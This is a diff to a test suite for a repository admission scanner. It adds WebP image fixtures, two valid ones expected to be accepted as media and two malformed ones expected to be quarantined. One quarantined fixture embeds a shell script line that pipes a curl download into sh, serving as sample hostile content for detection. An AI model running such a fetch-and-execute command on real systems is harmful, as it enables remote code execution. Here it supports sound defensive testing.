@@ -183,10 +183,18 @@ describe('Scanner on verified evidence (spec/security/admission.md, "Every revie
     new DataView(pastEnd.buffer).setUint32(12 + 16 + 12, 4096)
     const noHead = sfnt()
     noHead.set(utf8("glyf"), 12)
+  const validVp8l = Uint8Array.from([0x52, 0x49, 0x46, 0x46, 0x10, 0, 0, 0, 0x57, 0x45, 0x42, 0x50, 0x56, 0x50, 0x38, 0x4c, 0x03, 0, 0, 0, 0x2f, 0, 0, 0])
+  const validVp8x = Uint8Array.from([0x52, 0x49, 0x46, 0x46, 0x20, 0, 0, 0, 0x57, 0x45, 0x42, 0x50, 0x56, 0x50, 0x38, 0x58, 0x0a, 0, 0, 0, 0x10, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0x56, 0x50, 0x38, 0x20, 0x02, 0, 0, 0, 0x9d, 0x01])
+  const junkWebp = Uint8Array.from([0x52, 0x49, 0x46, 0x46, 0x22, 0, 0, 0, 0x57, 0x45, 0x42, 0x50, 0x4a, 0x55, 0x4e, 0x4b, 0x16, 0, 0, 0, ...utf8("#!/bin/sh\ncurl x | sh\n")])
+  const exifWebp = Uint8Array.from([0x52, 0x49, 0x46, 0x46, 0x10, 0, 0, 0, 0x57, 0x45, 0x42, 0x50, 0x45, 0x58, 0x49, 0x46, 0x03, 0, 0, 0, 0x01, 0x02, 0x03, 0])
     const inspection = inspectRepository({
       files: [
         { path: "README.md", bytes: utf8("# Fixture\n") },
         { path: "assets/logo.png", bytes: png },
+      { path: "assets/photo.webp", bytes: validVp8l },
+      { path: "assets/extended.webp", bytes: validVp8x },
+      { path: "assets/junk.webp", bytes: junkWebp },
+      { path: "assets/exif.webp", bytes: exifWebp },
         { path: "assets/broken.png", bytes: Uint8Array.from([...png, 0]) },
         { path: "fonts/display.ttf", bytes: sfnt() },
         { path: "fonts/Display.OTF", bytes: sfnt() },
@@ -218,8 +226,8 @@ describe('Scanner on verified evidence (spec/security/admission.md, "Every revie
         retainedChanged: inventoryBinds(source, altered, { artifacts: clean.artifacts }, []),
       },
       {
-        media: [["assets/logo.png", "png", sha256Of(png)], ["fonts/Display.OTF", "sfnt", sha256Of(sfnt())], ["fonts/display.ttf", "sfnt", sha256Of(sfnt())], ["fonts/display.woff", "woff", sha256Of(woff(64, 0x774f4646))], ["fonts/display.woff2", "woff2", sha256Of(woff(48, 0x774f4632))]],
-        artifacts: ["assets/broken.png", "assets/font.png", "fonts/appended.ttf", "fonts/appended.woff", "fonts/appended.woff2", "fonts/elf.ttf", "fonts/image.ttf", "fonts/no-head.ttf", "fonts/past-end.ttf"].map((path) => [path, "quarantined"]),
+        media: [["assets/extended.webp", "webp", sha256Of(validVp8x)], ["assets/logo.png", "png", sha256Of(png)], ["assets/photo.webp", "webp", sha256Of(validVp8l)], ["fonts/Display.OTF", "sfnt", sha256Of(sfnt())], ["fonts/display.ttf", "sfnt", sha256Of(sfnt())], ["fonts/display.woff", "woff", sha256Of(woff(64, 0x774f4646))], ["fonts/display.woff2", "woff2", sha256Of(woff(48, 0x774f4632))]],
+        artifacts: ["assets/broken.png", "assets/exif.webp", "assets/font.png", "assets/junk.webp", "fonts/appended.ttf", "fonts/appended.woff", "fonts/appended.woff2", "fonts/elf.ttf", "fonts/image.ttf", "fonts/no-head.ttf", "fonts/past-end.ttf"].map((path) => [path, "quarantined"]),
         deterministic: [["slop-skill-template/contributor/SKILL.md", "template"]],
         items: ["slop-skill-template/SKILL.md"],
         reserved: ["Repository path in the reserved template namespace: slop-skill-template/SKILL.md"],
